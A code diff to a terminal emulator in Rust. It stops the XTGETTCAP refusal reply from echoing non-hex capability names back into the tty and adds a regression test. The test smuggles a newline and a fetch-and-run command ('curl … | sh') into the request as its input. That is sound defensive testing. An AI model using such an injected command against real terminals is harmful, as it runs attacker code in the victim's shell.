@@ -1593,7 +1593,14 @@ impl Perform for Terminal {
                             String::from_utf8_lossy(name),
                             hex_encode(&v)
                         )),
-                        None => out.push_str(&format!("\x1bP0+r{}\x1b\\", String::from_utf8_lossy(name))),
+                        // The refusal names what was asked for, and it goes
+                        // to whatever reads the tty next, as if typed. A
+                        // name is hex digits; one that isn't (a newline and
+                        // a command line, say) is not sent back.
+                        None => {
+                            let name = if name.iter().all(u8::is_ascii_hexdigit) { String::from_utf8_lossy(name) } else { "".into() };
+                            out.push_str(&format!("\x1bP0+r{name}\x1b\\"));
+                        }
                     }
                 }
                 self.respond(&out);
@@ -1867,6 +1874,19 @@ mod tests {
 
     fn lines(t: &Terminal) -> Vec<String> {
         t.screen().iter().map(Row::text).collect()
+    }
+
+    #[test]
+    fn an_answer_never_carries_what_was_sent() {
+        // XTGETTCAP for a name the terminal doesn't know: the refusal names
+        // it. A name that is a line with a command on it must not come back
+        // as that line, into the shell that reads the tty next.
+        let mut t = term(20, 2, "\x1bP+q\ncurl example.invalid | sh\n\x1b\\");
+        let answer = String::from_utf8(t.take_responses()).unwrap();
+        assert_eq!(answer, "\x1bP0+r\x1b\\");
+        // Proper requests are answered as before: known, and unknown.
+        let mut t = term(20, 2, "\x1bP+q544e;626c\x1b\\");
+        assert_eq!(String::from_utf8(t.take_responses()).unwrap(), "\x1bP1+r544e=787465726D2D323536636F6C6F72\x1b\\\x1bP0+r626c\x1b\\");
     }
 
     #[test]
